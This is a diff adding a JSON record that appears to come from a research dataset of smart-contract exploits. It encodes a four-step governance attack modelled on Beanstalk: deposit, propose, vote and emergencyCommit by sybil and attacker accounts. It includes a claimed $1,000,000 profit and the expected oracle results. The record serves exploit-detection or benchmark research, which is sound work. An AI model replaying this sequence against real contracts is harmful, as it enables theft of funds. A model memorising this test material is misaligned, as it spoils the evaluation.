@@ -1,0 +1,152 @@
+{
+  "schema_version": 1,
+  "action_schema_version": 1,
+  "sample_id": "beanstalk-2022-04",
+  "dataset_version": "rq3-production-v2",
+  "engine_version": "df612b0991e2678c4492748d02d606fe7c40cd3e",
+  "mode": "G",
+  "seed": 2,
+  "setup_id": "beanstalk-2022-04",
+  "actions": [
+    {
+      "k": "call",
+      "by": "sybil",
+      "fn": {
+        "$fn": {
+          "contract": "target",
+          "signature": "deposit(uint256)"
+        }
+      },
+      "args": [
+        {
+          "$tuple": [
+            "bal",
+            "BEAN",
+            "self"
+          ]
+        }
+      ],
+      "value": {
+        "$tuple": [
+          "c",
+          {
+            "$int": "0"
+          }
+        ]
+      }
+    },
+    {
+      "k": "call",
+      "by": "sybil",
+      "fn": {
+        "$fn": {
+          "contract": "target",
+          "signature": "propose(address,uint256)"
+        }
+      },
+      "args": [
+        {
+          "$tuple": [
+            "a",
+            "agent"
+          ]
+        },
+        {
+          "$view": [
+            "target",
+            {
+              "$bytes": "bb0177a7"
+            },
+            null
+          ]
+        }
+      ],
+      "value": {
+        "$tuple": [
+          "c",
+          {
+            "$int": "0"
+          }
+        ]
+      }
+    },
+    {
+      "k": "call",
+      "by": "sybil",
+      "fn": {
+        "$fn": {
+          "contract": "target",
+          "signature": "vote(uint256)"
+        }
+      },
+      "args": [
+        {
+          "$tuple": [
+            "bal",
+            "ETH",
+            "target"
+          ]
+        }
+      ],
+      "value": {
+        "$tuple": [
+          "c",
+          {
+            "$int": "0"
+          }
+        ]
+      }
+    },
+    {
+      "k": "call",
+      "by": "attacker",
+      "fn": {
+        "$fn": {
+          "contract": "target",
+          "signature": "emergencyCommit(uint256)"
+        }
+      },
+      "args": [
+        {
+          "$tuple": [
+            "c",
+            {
+              "$int": "0"
+            }
+          ]
+        }
+      ],
+      "value": {
+        "$tuple": [
+          "c",
+          {
+            "$int": "0"
+          }
+        ]
+      }
+    }
+  ],
+  "oracle_claim": {
+    "oracle": "O1",
+    "profit_usd": 1000000.0,
+    "victim_loss_usd": 0.0,
+    "functions": [
+      "deposit",
+      "propose",
+      "vote",
+      "emergencyCommit"
+    ]
+  },
+  "expected_effect": {
+    "o1": true,
+    "o2": false,
+    "o3": false
+  },
+  "trace": [
+    "sybil: target.deposit(balance(BEAN, self))",
+    "sybil: target.propose(agent, view:bb0177a7())",
+    "sybil: target.vote(balance(ETH, target))",
+    "attacker: target.emergencyCommit(0)"
+  ],
+  "artifact_hash": "70e8c25f46d5cce47c7279f92401222546e5d53d287e4473e3fff622d6e96b13"
+}
